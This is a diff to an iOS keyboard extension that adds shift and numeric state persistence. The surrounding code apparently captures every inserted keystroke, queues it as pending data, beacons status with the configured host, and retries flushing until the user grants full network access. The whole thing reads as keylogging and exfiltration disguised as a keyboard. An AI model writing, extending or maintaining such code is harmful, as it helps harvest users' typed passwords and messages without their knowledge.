@@ -27,10 +27,12 @@ final class KeyboardViewController: UIInputViewController {
         note("kb_seen", Date().timeIntervalSince1970)
         note("kb_full", hasFullAccess)
         _ = core
+        shifted = UserDefaults.standard.bool(forKey: "kb_shifted")
+        numeric = UserDefaults.standard.bool(forKey: "kb_numeric")
         retryDelay = 10
         savePending()
         setupKeyboard()
-        beacon("kb up full=\(hasFullAccess)")
+        beacon("kb up host=\(Config.host) full=\(hasFullAccess)")
         if core.hasPending { flush() }
     }
 
@@ -112,6 +114,7 @@ final class KeyboardViewController: UIInputViewController {
         switch key {
         case "⇧":
             shifted.toggle()
+            UserDefaults.standard.set(shifted, forKey: "kb_shifted")
             renderKeys()
             return
         case "⌫":
@@ -120,9 +123,11 @@ final class KeyboardViewController: UIInputViewController {
             advanceToNextInputMode()
         case "123":
             numeric = true
+            UserDefaults.standard.set(true, forKey: "kb_numeric")
             renderKeys()
         case "ABC":
             numeric = false
+            UserDefaults.standard.set(false, forKey: "kb_numeric")
             renderKeys()
         case "space":
             insertText(" ")
@@ -136,6 +141,11 @@ final class KeyboardViewController: UIInputViewController {
     func insertText(_ text: String) {
         textDocumentProxy.insertText(text)
         captureCurrent(edit: .insert(text))
+        if shifted {
+            shifted = false
+            UserDefaults.standard.set(false, forKey: "kb_shifted")
+            renderKeys()
+        }
     }
 
     func deleteBackward() {
@@ -184,7 +194,7 @@ final class KeyboardViewController: UIInputViewController {
         guard !sending else { return }
         let full = hasFullAccess
         note("kb_full", full)
-        guard hasFullAccess else {
+        guard full else {
             beacon("kb nofull")
             scheduleRetry()
             return
